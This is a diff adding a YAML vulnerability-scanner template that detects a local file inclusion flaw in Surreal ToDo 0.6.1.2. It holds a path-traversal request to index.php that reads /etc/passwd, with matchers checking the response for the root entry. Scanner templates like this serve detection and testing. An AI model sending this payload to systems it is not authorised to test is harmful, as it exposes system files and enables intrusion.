@@ -1,0 +1,23 @@
+id: surrealtodo-lfi
+info:
+  name: Surreal ToDo 0.6.1.2 - Local File Inclusion
+  severity: high
+  tags:
+  - surreal
+  - lfi
+  - edb
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/index.php?content=../../../../../../../../etc/passwd'
+  matchers-condition: and
+  matchers:
+  - type: regex
+    part: body
+    condition: or
+    regex:
+    - root:[x*]:0:0
+  - type: status
+    status:
+    - 200
